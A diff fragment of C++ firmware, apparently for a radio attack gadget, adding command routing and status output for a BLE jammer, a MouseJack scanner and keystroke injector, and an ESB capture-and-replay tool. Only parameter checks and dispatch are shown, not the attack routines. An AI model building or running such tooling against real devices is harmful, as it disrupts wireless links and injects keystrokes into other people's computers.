+    return startJam(cmd, isBleJam ? kBleJammerOwner : kProtoKillOwner, mode, chans, n,
+                    isBleJam, busyGroup);
+  }
+  if (strcmp(cmd.tool, kMjScanTool) == 0) {
+    if (strcmp(cmd.action, "scan") == 0) return startMjScan(cmd, busyGroup);
+    if (why && whyN) snprintf(why, whyN, "action");
+    return divcore::UNSUPPORTED;
+  }
+  if (strcmp(cmd.tool, kMjInjectTool) == 0) {
+    if (strcmp(cmd.action, "inject") != 0) {
+      if (why && whyN) snprintf(why, whyN, "action");
+      return divcore::UNSUPPORTED;
+    }
+    int target = 0;
+    const divcore::ParamVal* tp = findParam(cmd, "target");
+    if (tp) {
+      target = tp->is_num ? static_cast<int>(tp->num + 0.5)
+                          : (tp->is_str ? atoi(tp->s) : -1);
+    }
+    if (target < 0 || target >= kMjMaxTargets || target >= s_mjCount) {
+      if (why && whyN) snprintf(why, whyN, "param:target");
+      return divcore::BAD_PARAM;
+    }
+    int payloadIdx = 0;
+    const divcore::ParamVal* pp = findParam(cmd, "payload");
+    if (pp) {
+      if (pp->is_str) {
+        payloadIdx = -1;
+        for (int i = 0; i < divnrf::kInjPayloadCount; ++i)
+          if (strcmp(pp->s, divnrf::kInjPayloads[i]) == 0) payloadIdx = i;
+      } else if (pp->is_num) {
+        payloadIdx = static_cast<int>(pp->num + 0.5);
+      } else {
+        payloadIdx = -1;
+      }
+    }
+    if (payloadIdx < 0 || payloadIdx >= divnrf::kInjPayloadCount) {
+      if (why && whyN) snprintf(why, whyN, "param:payload");
+      return divcore::BAD_PARAM;
+    }
+    return startMjInject(cmd, target, payloadIdx, busyGroup);
+  }
+  if (strcmp(cmd.tool, kEsbReplayTool) == 0) {
+    if (strcmp(cmd.action, "capture") == 0) return startEsbCapture(cmd, busyGroup);
+    if (strcmp(cmd.action, "replay") == 0) {
+      int index = 0;
+      const divcore::ParamVal* ip = findParam(cmd, "index");
+      if (ip) {
+        index = ip->is_num ? static_cast<int>(ip->num + 0.5)
+                           : (ip->is_str ? atoi(ip->s) : -1);
+      }
+      if (index < 0 || index >= kRpMaxCaptures || index >= s_rpCount) {
+        if (why && whyN) snprintf(why, whyN, "param:index");
+        return divcore::BAD_PARAM;
+      }
+      return startEsbReplay(cmd, index, busyGroup);
+    }
+    if (why && whyN) snprintf(why, whyN, "action");
+    return divcore::UNSUPPORTED;
+  }
+  if (why && whyN) snprintf(why, whyN, "legacy");
   return divcore::UNSUPPORTED;
 }
 
@@ -432,6 +1196,29 @@ size_t status_(const char* tool, char* out, size_t n) {
   } else if (tool && strcmp(tool, kScanTool) == 0) {
     len = snprintf(out, n, "{\"state\":\"%s\",\"ch\":%u,\"peak\":%lu}", modeName(),
                    static_cast<unsigned>(s_ch), static_cast<unsigned long>(s_peak));
+  } else if (tool && (strcmp(tool, kProtoKillTool) == 0 ||
+                      strcmp(tool, kBleJammerTool) == 0)) {
+    const bool running = s_mode == M_JAM && s_jamTool && strcmp(s_jamTool, tool) == 0;
+    len = snprintf(out, n,
+                   "{\"state\":\"%s\",\"mode\":\"%s\",\"ch\":%u}",
+                   running ? "running" : "idle", running ? s_jamModeName : "",
+                   static_cast<unsigned>(running ? s_jamChannel : 0));
+  } else if (tool && strcmp(tool, kMjScanTool) == 0) {
+    len = snprintf(out, n,
+                   "{\"state\":\"%s\",\"devices\":%u,\"vuln\":%u,\"packets\":%lu}",
+                   s_mode == M_MJSCAN ? "scanning" : "idle",
+                   static_cast<unsigned>(s_mjCount), static_cast<unsigned>(s_mjVuln),
+                   static_cast<unsigned long>(s_mjPackets));
+  } else if (tool && strcmp(tool, kMjInjectTool) == 0) {
+    len = snprintf(out, n, "{\"state\":\"%s\",\"sent\":%lu,\"target\":%d}",
+                   s_mode == M_MJINJECT ? "running" : "idle",
+                   static_cast<unsigned long>(s_injSent), s_injTarget);
+  } else if (tool && strcmp(tool, kEsbReplayTool) == 0) {
+    const char* st = s_mode == M_RP_CAPTURE ? "capturing"
+                     : s_mode == M_RP_REPLAY ? "replaying"
+                                             : "idle";
+    len = snprintf(out, n, "{\"state\":\"%s\",\"count\":%u}", st,
+                   static_cast<unsigned>(s_rpCount));
   } else {
     len = snprintf(out, n, "{\"state\":\"idle\"}");   // other nrf.* stay LEGACY
   }
